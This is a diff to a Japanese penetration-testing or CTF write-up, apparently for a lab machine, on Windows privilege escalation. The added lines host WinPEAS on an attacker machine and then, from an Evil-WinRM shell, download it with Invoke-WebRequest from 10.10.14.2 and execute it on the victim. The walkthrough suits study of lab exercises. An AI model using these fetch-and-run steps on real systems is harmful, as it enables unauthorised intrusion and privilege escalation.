@@ -233,12 +233,25 @@ Info: Establishing connection to remote endpoint
 ## 管理者権限を取得
 
 ### WinPEAS
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
 
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
+権限昇格するための
+kali上にWinPEASをダウンロードしてきて、HTTPサーバを立てる。
+```text
+$ ls
+winPEASx64.exe
+$ python3 -m http.server 8080
+```
 
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
+wgetの代わりに、``` Invoke-WebRequest```を使った。
+```text
+*Evil-WinRM* PS C:\Users\tony\Documents> Invoke-WebRequest -Uri "http://10.10.14.2:8080/winPEASx64.exe" -OutFile "aaa.exe"
+
+*Evil-WinRM* PS C:\Users\tony\Documents> ./aaa.exe
+```
+
+
+
+
 
 
 ### viの権限昇格
